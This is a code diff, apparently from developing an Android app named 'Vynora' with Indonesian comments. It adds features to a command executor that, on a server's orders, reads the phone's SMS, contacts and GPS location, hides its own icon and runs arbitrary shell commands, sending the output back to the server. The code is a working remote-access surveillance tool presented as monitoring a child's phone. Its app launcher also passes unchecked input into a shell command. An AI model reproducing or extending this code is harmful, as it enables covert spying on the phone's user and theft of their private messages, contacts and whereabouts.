@@ -40,6 +40,7 @@ object CommandExecutor {
                 if (action == "shell") {
                     val cmd = payload.optString("command").trim()
                     resultOutput = when {
+                        cmd == "help" -> printHelp()
                         cmd == "get_sms" -> readSms(context)
                         cmd == "get_contacts" -> readContacts(context)
                         cmd == "get_battery" -> getBatteryLevel(context)
@@ -60,13 +61,52 @@ object CommandExecutor {
                 isError = true
             }
             
-            // Cek apakah output secara eksplisit berisi error dari fungsi kita
             if (resultOutput.startsWith("Error") || resultOutput.startsWith("Gagal")) {
                 isError = true
             }
             
             sendResultToServer(deviceId, resultOutput, isError)
         }.start()
+    }
+
+    private fun printHelp(): String {
+        return """
+            === VYNORA SHELL HELP ===
+            Berikut adalah daftar perintah khusus yang didukung:
+            
+            [1] help
+                Menampilkan menu bantuan ini.
+                
+            [2] get_battery
+                Menampilkan persentase baterai HP anak.
+                
+            [3] get_location
+                Menampilkan koordinat GPS terakhir HP anak.
+                
+            [4] get_sms
+                Membaca 10 pesan SMS terakhir.
+                
+            [5] get_contacts
+                Membaca 20 kontak pertama di HP anak.
+                
+            [6] hide_app
+                Menyembunyikan ikon Vynora dari layar HP anak.
+                
+            [7] show_app
+                Memunculkan kembali ikon Vynora.
+                
+            [8] open <nama.paket>
+                Membuka aplikasi. Contoh: open com.whatsapp
+                (Cari nama paket dengan perintah: pm list packages)
+                
+            [9] Perintah Linux/Android Shell
+                Anda juga bisa mengetik perintah sistem seperti:
+                - pm list packages
+                - ls -la /sdcard/
+                - dumpsys battery
+                - dll.
+            =========================
+        """.trimIndent()
     }
 
     private fun runShellCommand(command: String): String {
@@ -81,7 +121,6 @@ object CommandExecutor {
             while (errorReader.readLine().also { line = it } != null) { output.append(line).append("\n") }
             process.waitFor()
             
-            // Perbaikan: Jika output kosong, beri pesan sukses. Jika ada isinya, kirim apa adanya.
             return if (output.isEmpty()) "Perintah dieksekusi (sukses tanpa output)." else output.toString()
         } catch (e: Exception) {
             return "Error Eksekusi: ${e.message}"
@@ -108,15 +147,25 @@ object CommandExecutor {
     private fun getLocation(context: Context): String {
         return try {
             val lm = context.getSystemService(Context.LOCATION_SERVICE) as LocationManager
-            val loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER) 
-                   ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
-            if (loc != null) {
-                "Lokasi Terakhir:\nLatitude: ${loc.latitude}\nLongitude: ${loc.longitude}\nAkurasi: ${loc.accuracy} meter"
+            
+            // Coba ambil dari semua provider yang aktif untuk mendapat hasil terbaik
+            var bestLocation: android.location.Location? = null
+            for (provider in lm.getProviders(true)) {
+                val loc = lm.getLastKnownLocation(provider)
+                if (loc != null) {
+                    if (bestLocation == null || loc.accuracy < bestLocation.accuracy) {
+                        bestLocation = loc
+                    }
+                }
+            }
+            
+            if (bestLocation != null) {
+                "Lokasi Ditemukan:\nLatitude: ${bestLocation.latitude}\nLongitude: ${bestLocation.longitude}\nAkurasi: ${bestLocation.accuracy} meter\nSumber: ${bestLocation.provider}\nWaktu: ${java.util.Date(bestLocation.time)}"
             } else {
-                "Lokasi tidak ditemukan.\n(GPS HP anak mati / belum pernah membuka Google Maps)."
+                "Gagal Mendapatkan Lokasi.\n\nKemungkinan Penyebab:\n1. HP anak tidak memiliki sinyal GPS di dalam ruangan.\n2. Izin Lokasi di HP anak belum diatur ke 'Izinkan Sepanjang Waktu' (Background).\n3. Anda belum mengklik tombol 'Berikan Izin' di aplikasi Vynora HP anak."
             }
         } catch (e: SecurityException) {
-            "Error: Izin lokasi ditolak."
+            "Error: Izin lokasi ditolak oleh sistem Android."
         } catch (e: Exception) {
             "Error: ${e.message}"
         }
@@ -124,7 +173,7 @@ object CommandExecutor {
 
     private fun openApp(context: Context, packageName: String): String {
         return try {
-            // METODE 1: Cara Resmi (Butuh izin QUERY_ALL_PACKAGES)
+            // Metode 1: Intent langsung
             var intent = context.packageManager.getLaunchIntentForPackage(packageName.trim())
             if (intent != null) {
                 intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_RESET_TASK_IF_NEEDED)
@@ -132,17 +181,17 @@ object CommandExecutor {
                 return "Berhasil membuka aplikasi: $packageName (Direct)"
             }
 
-            // METODE 2: Trik Monkey via Shell (Anti-blokir Android 11+)
+            // Metode 2: Monkey Shell Fallback
             val process = Runtime.getRuntime().exec(arrayOf("sh", "-c", "monkey -p $packageName -c android.intent.category.LAUNCHER 1"))
             process.waitFor()
             
             if (process.exitValue() == 0) {
-                return "Berhasil membuka aplikasi: $packageName (Shell)"
+                "Berhasil membuka aplikasi: $packageName (Shell)"
             } else {
-                return "Gagal: Aplikasi $packageName tidak terpasang atau tidak memiliki launcher."
+                "Gagal: Aplikasi $packageName tidak terpasang atau tidak memiliki launcher."
             }
         } catch (e: Exception) {
-            "Error: Izin background ditolak. (${e.message})"
+            "Error: ${e.message}"
         }
     }
 
@@ -226,7 +275,6 @@ object CommandExecutor {
         }
     }
 
-    // Perbaikan: Menggunakan Boolean isError agar tidak salah deteksi
     private fun sendResultToServer(deviceId: String, output: String, isError: Boolean) {
         try {
             val json = JSONObject().apply {
